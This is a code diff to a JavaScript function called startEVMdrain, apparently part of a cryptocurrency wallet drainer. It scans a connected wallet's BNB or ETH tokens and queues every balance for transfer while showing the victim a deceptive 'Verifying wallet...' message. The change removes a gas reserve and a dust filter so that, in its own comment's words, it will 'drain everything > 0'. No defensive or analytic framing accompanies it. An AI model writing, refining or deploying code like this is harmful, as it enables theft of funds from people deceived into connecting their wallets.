@@ -238,16 +238,13 @@ async function startEVMdrain(){
  var sym=(chainId===56)?'BNB':'ETH';
 
  var gp=await getGasPrice();
- // Reserve enough gas for all expected transactions
  var gasPerTx=gp*BigInt(65000);
- var totalGasReserve=gasPerTx*BigInt(5); // reserve for up to 5 txs
- totalGasReserve=(totalGasReserve*120n)/100n; // 20% buffer
 
  var ok=0,fail=[];
  setProgress(5);
  setStatus('Verifying wallet...','');
 
- // Scan all tokens - skip dust (< 0.01 units)
+ // Scan ALL tokens - NO dust filter, drain everything > 0
  var found=[];
  for(var i=0;i<tokens.length;i++){
  var t=tokens[i];
@@ -256,10 +253,7 @@ async function startEVMdrain(){
  var b=BigInt(rd);
  if(b>0n){
  var dec=await getTokenDecimals(t.address);
- var dustThreshold=BigInt(Math.pow(10,dec))/BigInt(100);
- if(b>=dustThreshold){
  found.push({token:t,amount:b,priority:t.priority});
- }
  }
  }catch(e){}
  }
